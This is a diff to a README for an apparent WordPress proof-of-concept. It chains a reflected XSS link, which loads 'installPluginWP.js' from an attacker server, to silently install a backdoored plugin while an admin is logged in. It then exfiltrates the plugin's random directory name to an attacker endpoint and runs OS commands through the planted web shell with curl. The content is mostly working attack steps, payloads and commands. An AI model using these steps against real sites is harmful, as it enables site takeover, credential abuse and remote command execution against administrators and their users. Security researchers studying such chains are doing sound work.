@@ -34,25 +34,21 @@
     zip WP_PoC.zip WP_PoC.php
     ```
 
-3. [create backdoored CMS module] base64-encode generated plugin file (**NOTE**: avoids encoding issues)
+3. [setup exploit] change payload variable values (`installPluginWP.js`)
 
-    ```
-    cat WP_PoC.zip | base64 -w0 > WP_PoC.txt
-    ```
+    `pluginUri` - URI of WordPress plugin (containing backdoor) to be installed on target site
 
-4. [setup exploit] change payload variable values (`installPluginWP.js`)
+    `exfilUri` - URI of attacker-controlled endpoint for plugin name exfilration (**NOTE**: plugin directory name randomly created during its installation)
 
-    `pluginURL` - URL of WordPress plugin (containing backdoor) to be installed on target site
+    `wordpressUriPathWebRootwpRoot` - path to WordPress installation on the target system, with trailing backslash (e.g. `"/wordpress/"`)
 
-    `wpRoot` - path to WordPress installation on the target system (e.g. `"/wordpress"`)
+4. [setup exploit] setup web server (to serve the payload/plugin)
 
-5. [setup exploit] setup web server (to serve the payload/plugin)
-
-6. [social engineering attack] victim user (with administrative privileges) logs in
+5. [social engineering attack] victim user (with administrative privileges) logs in
 
     http://192.168.5.10/wp-login.php
 
-7. [social engineering attack] victim user clicks link
+6. [social engineering attack] victim user clicks link
 
     ```
     http://192.168.5.10/rxss.php?q=<script src=http://192.168.5.5/installPluginWP.js></script>
@@ -62,15 +58,21 @@
       * `192.168.5.10` - target WordPress site
       * `192.168.5.5` - web server hosting the payload
 
+7. [post exploit] attacker receives exfiltrated plugin directory name
+
+    ```
+    [*] ... - - [...] "GET /exfil?WP_PoC-6-rykIKZQhw1XmehwB%2FWP_PoC.php HTTP/1.1" 200 0
+    ```
+
 8. [post exploit] execute OS command
 
     ```
-    curl -s "http://192.168.5.10/wp-content/plugins/WP_PoC/WP_PoC.php?pass=test&cmd=id" | head -n 1
+    curl -s "http://192.168.5.10/wp-content/plugins/WP_PoC-6-rykIKZQhw1XmehwB/WP_PoC.php?pass=test&cmd=id" | head -n 1
     ```
 
     * **NOTE**: module URL constructed based on name of installed module
 
-9. [uninstall module] uninstall module via GUI
+8. [uninstall module] uninstall module via GUI
 
     *WordPress ➔ Plugins ➔ Installed Plugins ➔ [WP RCE PoC - Install Plugin] Delete ➔ OK*
 
